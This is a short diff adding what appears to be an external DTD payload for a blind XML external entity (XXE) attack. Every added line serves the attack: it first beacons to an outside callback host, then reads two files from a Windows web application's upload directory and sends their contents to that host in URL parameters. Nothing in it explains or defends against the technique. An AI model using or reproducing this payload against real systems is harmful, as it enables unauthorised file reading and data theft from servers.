@@ -1,0 +1,14 @@
+<!ENTITY % b SYSTEM "http://6ope.callback.red/i025-t1-ct-beacon-8e2fa5">
+%b;
+<!ENTITY % empty "">
+<!ENTITY % e0 "<!ENTITY &#x25; x0 SYSTEM 'http://6ope.callback.red/i025-t1-ct-empty-8e2fa5?d=%empty;'>">
+%e0;
+%x0;
+<!ENTITY % m1 SYSTEM "file:///D:/ezwebapp/webapps/defaultroot/upload/webplatform/interaction/1797591829588.txt">
+<!ENTITY % e1 "<!ENTITY &#x25; x1 SYSTEM 'http://6ope.callback.red/i025-t1-ct-m1-8e2fa5?d=%m1;'>">
+%e1;
+%x1;
+<!ENTITY % m2 SYSTEM "file:///D:/ezwebapp/webapps/defaultroot/upload/webplatform/interaction/1797596274515.txt">
+<!ENTITY % e2 "<!ENTITY &#x25; x2 SYSTEM 'http://6ope.callback.red/i025-t1-ct-m2-8e2fa5?d=%m2;'>">
+%e2;
+%x2;
